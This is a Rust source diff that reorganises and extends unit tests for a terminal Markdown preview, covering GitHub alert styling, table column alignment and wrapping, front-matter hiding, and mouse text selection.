-    /// #1385 negative: only the first line opens front matter. A `---`
-    /// further down is still a rule, and text over one still a heading.
-    #[test]
-    fn a_later_rule_and_setext_heading_still_render() {
-        let rule = "\u{2500}".repeat(RULE_COLS);
-        let text = all_text(&render("Intro\n\n---\n\nkey: value\n---\n\nAfter\n"));
-        assert!(text.contains(&rule), "{text}");
-        assert!(text.contains("key: value"), "{text}");
-        assert!(text.contains("After"), "{text}");
-        let lines = render("Intro\n\nSetext\n---\n");
-        let heading = lines
-            .iter()
-            .flat_map(|l| l.spans.iter())
-            .find(|s| s.content.as_ref() == "Setext")
-            .expect("the setext heading renders");
-        assert!(heading.style.add_modifier.contains(Modifier::BOLD));
-    }
-
-    #[test]
     fn code_block_text_follows_the_theme_palette_not_base16() {
         // A fence in a language the highlighter doesn't know (and any gap the
         // highlighter leaves) must paint the ACTIVE theme's code foreground.
-        // The hardcoded Base16 slate left cold-grey code islands inside an
-        // otherwise-themed Gruvbox/Dracula preview.
         let theme = *crate::theme::Theme::all()
             .iter()
             .find(|t| t.syntax().fg != crate::theme::SyntaxPalette::BASE16.fg)
@@ -3540,6 +3507,347 @@ mod tests {
             Some(Color::Rgb(r, g, b)),
             "unhighlighted code must wear the theme's code fg, not Base16 slate"
         );
+    }
+
+    /// GitHub alerts draw coloured title rows and bars (including around nested
+    /// code, tables, and runnable fences), while plain quotes and unknown
+    /// `[!KIND]` markers stay muted italic blockquotes (#1386).
+    #[test]
+    fn github_alerts_render_coloured_bars_and_preserve_plain_quotes() {
+        let lines = render("> [!WARNING]\n> text");
+        let rows: Vec<String> = lines.iter().map(text_of).collect();
+        assert_eq!(rows, ["\u{258e} \u{ea6c} Warning", "\u{258e} text"]);
+        // One cell per glyph: the icon must not push the title right.
+        assert_eq!(cells(&rows[0]), 11);
+        let warning = Theme::default().ui(Color::Rgb(0xcc, 0xa7, 0x00));
+        for line in &lines {
+            assert_eq!(line.spans[0].style.fg, Some(warning), "bar of {line:?}");
+        }
+        let title = lines[0].spans[1].style;
+        assert_eq!(title.fg, Some(warning));
+        assert!(title.add_modifier.contains(Modifier::BOLD));
+        assert!(
+            !lines[1].spans[1]
+                .style
+                .add_modifier
+                .contains(Modifier::ITALIC)
+        );
+
+        for (marker, label) in [
+            ("NOTE", "Note"),
+            ("TIP", "Tip"),
+            ("IMPORTANT", "Important"),
+            ("CAUTION", "Caution"),
+        ] {
+            let rows: Vec<String> = render(&format!("> [!{marker}]\n> body"))
+                .iter()
+                .map(text_of)
+                .collect();
+            assert!(rows[0].ends_with(&format!(" {label}")), "{rows:?}");
+            assert_eq!(rows[1..], ["\u{258e} body"], "{marker}");
+        }
+
+        // Plain quotes and unknown alert kinds stay dim italic blockquotes.
+        for (md, row) in [
+            ("> quoted wisdom", "\u{258e} quoted wisdom"),
+            ("> [!UNKNOWN]\n> text", "\u{258e} [!UNKNOWN] text"),
+        ] {
+            let lines = render(md);
+            let rows: Vec<String> = lines.iter().map(text_of).collect();
+            assert_eq!(rows, [row]);
+            assert_eq!(lines[0].spans[0].style.fg, Some(Theme::default().ui(DIM)));
+            assert!(
+                lines[0].spans[1]
+                    .style
+                    .add_modifier
+                    .contains(Modifier::ITALIC),
+                "{md:?}"
+            );
+        }
+
+        // Code blocks, tables, and runnable fences inside alerts keep the bar / play glyph.
+        let nested = render(
+            "> [!WARNING]\n> ```rust\n> let x = 1;\n> ```\n>\n> | a | b |\n> | - | - |\n> | 1 | 2 |",
+        );
+        let nested_rows: Vec<String> = nested.iter().map(text_of).collect();
+        let row = |needle: &str| {
+            nested
+                .iter()
+                .find(|l| text_of(l).contains(needle))
+                .unwrap_or_else(|| panic!("{needle:?} in {nested_rows:?}"))
+        };
+        assert_eq!(text_of(row("let x = 1;")), "\u{258e} \u{258e} let x = 1;");
+        for needle in [
+            "let x = 1;",
+            "a \u{2502} b",
+            "\u{2500}\u{253c}\u{2500}",
+            "1 \u{2502} 2",
+        ] {
+            assert_eq!(row(needle).spans[0].style.fg, Some(warning), "{needle:?}");
+        }
+        let run = render("> [!TIP]\n> ```sh\n> make dev\n> ```");
+        let first = run
+            .iter()
+            .find(|l| text_of(l).contains("make dev"))
+            .expect("code row");
+        assert_eq!(first.spans[0].content.as_ref(), RUN_GLYPH, "{first:?}");
+        assert_eq!(text_of(first), format!("{RUN_GLYPH}\u{258e} make dev"));
+    }
+
+    /// Markdown tables pad columns to the widest cell by screen width (CJK wide
+    /// glyphs and combining marks), honour left/right/centre alignment without
+    /// leaking to subsequent tables, and pad short rows (#861).
+    #[test]
+    fn table_alignment_cell_width_and_missing_cell_padding() {
+        let basic = all_text(&render(
+            "| name | value |\n| --- | --- |\n| a | long-value |\n| bbbb | c |",
+        ));
+        assert!(basic.contains("name \u{2502} value"), "got:\n{basic}");
+        assert!(basic.contains("a    \u{2502} long-value"), "got:\n{basic}");
+        assert!(basic.contains("\u{2500}\u{253c}\u{2500}"), "got:\n{basic}");
+
+        // Left, right, centre, and default delimiter alignment.
+        let aligned: Vec<String> = render(
+            "| item | amount | note | kind |\n\
+             | :--- | ---: | :---: | --- |\n\
+             | rent | 1200 | due | x |\n\
+             | tea | 5 | ok, paid | yy |",
+        )
+        .iter()
+        .map(text_of)
+        .collect();
+        let row = |first: &str| {
+            aligned
+                .iter()
+                .find(|r| r.starts_with(first))
+                .unwrap_or_else(|| panic!("no row starting {first:?} in {aligned:#?}"))
+                .clone()
+        };
+        assert_eq!(
+            row("item"),
+            "item \u{2502} amount \u{2502}   note   \u{2502} kind"
+        );
+        assert_eq!(
+            row("rent"),
+            "rent \u{2502}   1200 \u{2502}   due    \u{2502} x   "
+        );
+        assert_eq!(
+            row("tea"),
+            "tea  \u{2502}      5 \u{2502} ok, paid \u{2502} yy  "
+        );
+
+        // Wide CJK cells align seams and row widths by screen cells.
+        let wide_right =
+            render("| category | amount |\n| --- | ---: |\n| 食費 (food) | 300 |\n| rent | 1200 |");
+        let seams: Vec<(String, usize)> = wide_right
+            .iter()
+            .map(text_of)
+            .filter_map(|t| {
+                let at = t.find(['\u{2502}', '\u{253c}'])?;
+                Some((t.clone(), cells(&t[..at])))
+            })
+            .collect();
+        assert_eq!(seams.len(), 4, "header, rule and two rows: {seams:#?}");
+        assert!(
+            seams.iter().all(|(_, col)| *col == seams[0].1),
+            "{seams:#?}"
+        );
+        let widths: Vec<usize> = seams.iter().map(|(t, _)| cells(t)).collect();
+        assert!(widths.iter().all(|w| *w == widths[0]), "{seams:#?}");
+
+        let pipe_rows = |md: &str| -> Vec<String> {
+            render(md)
+                .iter()
+                .map(text_of)
+                .filter(|t| t.contains('\u{2502}'))
+                .collect()
+        };
+        assert_eq!(
+            pipe_rows(
+                "| category | amount |\n| --- | --- |\n| 食費 (food) | 300 |\n| rent | 1200 |"
+            ),
+            [
+                "category    \u{2502} amount",
+                "食費 (food) \u{2502} 300   ",
+                "rent        \u{2502} 1200  ",
+            ]
+        );
+        // Combining accent takes zero extra cells.
+        assert_eq!(
+            pipe_rows("| name | n |\n| --- | --- |\n| cafe\u{301} | 1 |\n| tea | 2 |"),
+            [
+                "name \u{2502} n",
+                "cafe\u{301} \u{2502} 1",
+                "tea  \u{2502} 2"
+            ]
+        );
+        // Short row leaves aligned blank padding.
+        assert_eq!(
+            pipe_rows("| a | b |\n| --- | ---: |\n| x |\n| yy | 12 |"),
+            ["a  \u{2502}  b", "x  \u{2502}   ", "yy \u{2502} 12"]
+        );
+
+        // Alignment does not leak from one table into the next.
+        let two_tables: Vec<String> =
+            render("| n |\n| ---: |\n| 1 |\n| 100 |\n\ntext\n\n| m |\n| --- |\n| 1 |\n| 100 |")
+                .iter()
+                .map(text_of)
+                .collect();
+        let ones: Vec<&String> = two_tables.iter().filter(|r| r.trim() == "1").collect();
+        assert_eq!(ones, ["  1", "1  "], "{two_tables:#?}");
+    }
+
+    /// #1056: wide tables fit the preview width by shrinking the widest
+    /// columns first, wrapping cell text inside its own column with aligned
+    /// `│` seams, drawing the header rule at the fitted width, preserving
+    /// inline styles/links inside cells, and clipping with `…` if even
+    /// minimum column widths exceed the pane.
+    #[test]
+    fn wide_table_wraps_inside_cells_and_keeps_seams_aligned() {
+        let md = "\
+| Requirement | Why |
+| --- | --- |
+| A fairly long first column cell that sets the column width | A second column with enough words to run past the right edge of the preview pane |
+| **Rust** 1.85+ and `cargo` | Builds the binary and runs the [test suite](docs/TEST.md) across platforms |
+";
+        let mut reg = LangRegistry::new();
+        let (lines, _, _, _, links, has_tables) = render_markdown_mapped_at_width(
+            md,
+            Theme::default(),
+            &mut reg,
+            None,
+            BlockOutputs::new(),
+            Some(80),
+        );
+        assert!(has_tables);
+        let table_rows: Vec<&Line<'static>> = lines
+            .iter()
+            .filter(|l| {
+                let t = text_of(l);
+                t.contains('\u{2502}') || t.contains('\u{253c}')
+            })
+            .collect();
+        assert!(
+            table_rows.len() > 4,
+            "prose cells must wrap into multiple table rows: {table_rows:#?}"
+        );
+        let seam_col = |t: &str| {
+            let at = t
+                .find(['\u{2502}', '\u{253c}'])
+                .expect("every table line has a seam");
+            cells(&t[..at])
+        };
+        let expected_seam = seam_col(&text_of(table_rows[0]));
+        for row in &table_rows {
+            let t = text_of(row);
+            assert!(
+                cells(&t) <= 80,
+                "row exceeded 80 cells ({}): {t:?}",
+                cells(&t)
+            );
+            assert_eq!(
+                seam_col(&t),
+                expected_seam,
+                "every row seam must line up at col {expected_seam}: {t:?}"
+            );
+        }
+        // Only one header rule line (`┼`) at the fitted width.
+        let rules: Vec<String> = table_rows
+            .iter()
+            .map(|l| text_of(l))
+            .filter(|t| t.contains('\u{253c}'))
+            .collect();
+        assert_eq!(rules.len(), 1, "single header separator rule: {rules:#?}");
+        // Inline styles and links survive inside cells.
+        let bold_rust = lines.iter().flat_map(|l| l.spans.iter()).find(|s| {
+            s.content.as_ref() == "Rust" && s.style.add_modifier.contains(Modifier::BOLD)
+        });
+        assert!(bold_rust.is_some(), "bold span preserved in table cell");
+        let code_cargo = lines.iter().flat_map(|l| l.spans.iter()).find(|s| {
+            s.content.as_ref() == "cargo" && s.style.fg == Some(Theme::default().ui(CODE))
+        });
+        assert!(code_cargo.is_some(), "code span preserved in table cell");
+        assert_eq!(links.links.len(), 1, "link in table cell recorded");
+        assert_eq!(links.links[0].dest, "docs/TEST.md");
+        assert!(!links.links[0].spans.is_empty());
+
+        // Narrow columns keep their natural width when a single prose column
+        // can absorb the shrink (4-column table at 104 cells).
+        let four_col = "\
+| # | Topic | Question it answers | File |
+| --- | --- | --- | --- |
+| 01 | Soil | What is in the soil (sand, clay, silt, organic matter, water, air)? Which parts change by season and which stay fixed? | `01-soil.md` |
+| 02 | **Weather** | For each month, how much rain falls, how warm is it, and how does that change what we can plant? | `02-weather.md` |
+";
+        let fitted = render_markdown_to_width(four_col, Theme::default(), &mut reg, 104);
+        let fitted_rows: Vec<String> = fitted
+            .iter()
+            .map(text_of)
+            .filter(|t| t.contains('\u{2502}') || t.contains('\u{253c}'))
+            .collect();
+        assert!(
+            fitted_rows.iter().all(|r| cells(r) <= 104),
+            "4-column table must fit 104 cells: {fitted_rows:#?}"
+        );
+        assert!(
+            fitted_rows.iter().any(|r| r.contains("02-weather.md")),
+            "short File column must stay intact while prose wraps: {fitted_rows:#?}"
+        );
+
+        // When even minimum widths exceed the pane, rows clip cleanly with `…`.
+        let many_cols = "\
+| ColumnOne | ColumnTwo | ColumnThree | ColumnFour | ColumnFive | ColumnSix |
+| --- | --- | --- | --- | --- | --- |
+| value-one | value-two | value-three | value-four | value-five | value-six |
+";
+        let clipped = render_markdown_to_width(many_cols, Theme::default(), &mut reg, 30);
+        let clipped_rows: Vec<String> = clipped
+            .iter()
+            .map(text_of)
+            .filter(|t| !t.is_empty())
+            .collect();
+        assert!(
+            clipped_rows
+                .iter()
+                .all(|r| cells(r) <= 30 && r.ends_with('\u{2026}')),
+            "oversized multi-column table must clip every row at 30 cells with …: {clipped_rows:#?}"
+        );
+    }
+
+    /// Leading YAML and TOML front matter is hidden without shifting source-map
+    /// lines, while later `---` rules and setext headings still render (#1385).
+    #[test]
+    fn front_matter_is_hidden_while_later_rules_and_setext_headings_render() {
+        let rule = "\u{2500}".repeat(RULE_COLS);
+        let md = "---\ntitle: Release notes\ndate: 2026-10-01\ntags: [a, b]\n---\n\n\
+                  Body text.\n\n## What's new\n";
+        let mut reg = LangRegistry::new();
+        let (lines, _, _, map, _) =
+            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
+        let text = all_text(&lines);
+        assert_eq!(text_of(&lines[0]), "Body text.", "{text}");
+        assert!(text.contains("What's new"), "{text}");
+        for absent in ["title", "2026-10-01", "tags", rule.as_str()] {
+            assert!(!text.contains(absent), "{absent:?} rendered: {text}");
+        }
+        assert_eq!(built_line_for_source(&map, 6), Some(0), "{map:?}");
+
+        let toml = all_text(&render(
+            "+++\ntitle = \"Hugo\"\ndraft = false\n+++\n\nBody.\n",
+        ));
+        assert_eq!(toml.trim(), "Body.");
+
+        // Later `---` renders as a rule, and text over `---` stays a setext heading.
+        let later = all_text(&render("Intro\n\n---\n\nkey: value\n---\n\nAfter\n"));
+        assert!(later.contains(&rule), "{later}");
+        assert!(later.contains("key: value") && later.contains("After"));
+        let setext = render("Intro\n\nSetext\n---\n");
+        let heading = setext
+            .iter()
+            .flat_map(|l| l.spans.iter())
+            .find(|s| s.content.as_ref() == "Setext")
+            .expect("the setext heading renders");
+        assert!(heading.style.add_modifier.contains(Modifier::BOLD));
     }
 }
 
@@ -3572,89 +3880,63 @@ mod preview_selection_tests {
             scroll_to_source: None,
             links: MdLinks::default(),
             follows: None,
+            built_width: None,
+            has_tables: false,
+            table_source: None,
         }
     }
 
-    /// Issue #215: the rendered Markdown view must be selectable. A drag
-    /// within one row copies that span; a multi-row drag keeps the visual
-    /// line structure; the selection is direction-agnostic.
+    /// Preview selection copies single/multi-row drags regardless of direction,
+    /// ignores zero-area clicks, keeps wide-glyph columns aligned, marks exact
+    /// dragged cells, and clamps past rendered rows (#215).
     #[test]
-    fn selection_text_extracts_the_rendered_rows() {
+    fn selection_extracts_and_marks_cells_across_rows_wide_glyphs_and_bounds() {
         let mut p = preview(&["Hello world", "second line", "third line"]);
-        // Single row, columns 0..=4 -> "Hello".
         p.selection = Some(((0, 0), (0, 4)));
         assert_eq!(p.selection_text(), "Hello");
-        // Multi-row: tail of row 0, all of row 1, head of row 2.
         p.selection = Some(((0, 6), (2, 4)));
         assert_eq!(p.selection_text(), "world\nsecond line\nthird");
-        // Dragging upward selects the same span.
+        // Upward drag selects the same span.
         p.selection = Some(((2, 4), (0, 6)));
         assert_eq!(p.selection_text(), "world\nsecond line\nthird");
-        // No selection copies nothing.
         p.selection = None;
         assert_eq!(p.selection_text(), "");
         assert!(!p.has_selection());
-    }
 
-    /// Review round 1: a plain click (anchor == head) is a caret, not a
-    /// selection: nothing tints and nothing copies.
-    #[test]
-    fn a_zero_area_click_is_not_a_selection() {
-        let mut p = preview(&["abcdef"]);
+        // Zero-area click is a caret, not a selection.
+        let mut p = preview(&["abcdef", "ghijkl"]);
         p.selection = Some(((0, 3), (0, 3)));
-        assert!(!p.has_selection(), "a click selects nothing");
-        assert!(!p.cell_selected(0, 3), "and tints nothing");
-        assert_eq!(p.selection_text(), "", "and copies nothing");
-    }
+        assert!(!p.has_selection());
+        assert!(!p.cell_selected(0, 3));
+        assert_eq!(p.selection_text(), "");
 
-    /// Review round 1: rows are stored per SCREEN COLUMN, so a wide glyph
-    /// (which owns one column and leaves an empty continuation cell) is
-    /// copied whole and the columns after it still address the right
-    /// characters.
-    #[test]
-    fn wide_glyphs_keep_columns_and_characters_aligned() {
-        // Columns:      0     1(cont) 2    3
-        let mut p = preview(&[""]);
-        p.rows = vec![vec![
+        // `cell_selected` marks exact dragged bounds across rows.
+        p.selection = Some(((0, 2), (1, 1)));
+        assert!(!p.cell_selected(0, 1), "before anchor");
+        assert!(p.cell_selected(0, 2), "anchor cell");
+        assert!(p.cell_selected(0, 5), "end of first row");
+        assert!(p.cell_selected(1, 0), "start of head row");
+        assert!(p.cell_selected(1, 1), "head cell");
+        assert!(!p.cell_selected(1, 2), "past head");
+        assert!(!p.cell_selected(2, 0), "below selection");
+
+        // Wide glyphs keep screen-column indexing aligned.
+        let mut wide = preview(&[""]);
+        wide.rows = vec![vec![
             "\u{5e83}".to_string(),
             String::new(),
             "a".to_string(),
             "b".to_string(),
         ]];
-        p.selection = Some(((0, 0), (0, 2)));
-        assert_eq!(
-            p.selection_text(),
-            "\u{5e83}a",
-            "the wide glyph and the character at column 2 come through"
-        );
-        p.selection = Some(((0, 2), (0, 3)));
-        assert_eq!(
-            p.selection_text(),
-            "ab",
-            "columns after a wide glyph still address their own characters"
-        );
-    }
+        wide.selection = Some(((0, 0), (0, 2)));
+        assert_eq!(wide.selection_text(), "\u{5e83}a");
+        wide.selection = Some(((0, 2), (0, 3)));
+        assert_eq!(wide.selection_text(), "ab");
 
-    #[test]
-    fn cell_selected_marks_exactly_the_dragged_cells() {
-        let mut p = preview(&["abcdef", "ghijkl"]);
-        p.selection = Some(((0, 2), (1, 1)));
-        assert!(!p.cell_selected(0, 1), "before the anchor column");
-        assert!(p.cell_selected(0, 2), "the anchor cell");
-        assert!(p.cell_selected(0, 5), "to the end of the first row");
-        assert!(p.cell_selected(1, 0), "the head row from column 0");
-        assert!(p.cell_selected(1, 1), "up to the head column");
-        assert!(!p.cell_selected(1, 2), "past the head column");
-        assert!(!p.cell_selected(2, 0), "below the selection");
-    }
-
-    /// A selection that outlives a rebuild (fewer rows) must not panic or
-    /// invent text.
-    #[test]
-    fn selection_past_the_rendered_rows_is_harmless() {
-        let mut p = preview(&["only row"]);
-        p.selection = Some(((0, 2), (9, 40)));
-        assert_eq!(p.selection_text(), "ly row");
+        // Selection extending past rendered rows is harmless.
+        let mut short = preview(&["only row"]);
+        short.selection = Some(((0, 2), (9, 40)));
+        assert_eq!(short.selection_text(), "ly row");
     }
 
     /// #931: a link keeps its destination and is hit exactly on the cells
